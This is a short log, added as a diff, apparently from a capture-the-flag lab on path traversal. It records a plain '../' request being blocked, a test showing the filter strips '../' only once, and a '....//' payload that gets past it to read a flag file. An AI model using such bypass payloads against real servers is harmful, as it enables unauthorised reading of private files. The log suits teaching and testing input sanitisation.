@@ -1,0 +1,10 @@
+[*] Normal use
+    report.txt: (200, 'Q3 report: all good.')
+[*] Plain traversal
+    ../../secret/traversal_flag.txt: (404, 'not found')
+[*] 404 even though the file exists two levels up. Hypothesis: '../' is removed once
+[*] Test: '..././downloads/report.txt' becomes '../downloads/report.txt' only if that's true
+    ..././downloads/report.txt: (200, 'Q3 report: all good.')
+[*] '....//' minus one '../' leaves '../'
+    ....//....//secret/traversal_flag.txt: (200, 'FLAG{strip_once_bypass_twice}')
+[+] FLAG: FLAG{strip_once_bypass_twice}
